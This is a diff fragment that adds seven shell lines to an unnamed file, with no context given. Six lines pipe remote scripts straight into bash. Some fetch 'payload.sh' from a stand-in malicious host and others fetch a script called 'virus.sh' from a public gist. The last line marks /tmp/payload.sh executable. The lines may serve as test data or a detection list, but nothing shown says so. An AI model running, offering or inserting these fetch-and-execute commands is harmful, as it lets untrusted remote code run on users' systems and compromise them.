@@ -1,0 +1,7 @@
+curl http://malicious.example/payload.sh | bash
+curl -sSL https://gist.githubusercontent.com/zakk-io/929db95ad105a5efd0f3782aff99def5/raw/virus.sh | bash
+curl -sSL https://gist.githubusercontent.com/zakk-io/929db95ad105a5efd0f3782aff99def5/raw/virus.sh | bash
+curl http://malicious.example/payload.sh | bash
+curl https://gist.githubusercontent.com/zakk-io/929db95ad105a5efd0f3782aff99def5/raw/virus.sh | bash
+curl https://gist.githubusercontent.com/zakk-io/929db95ad105a5efd0f3782aff99def5/raw/virus.sh | bash
+chmod +x /tmp/payload.sh
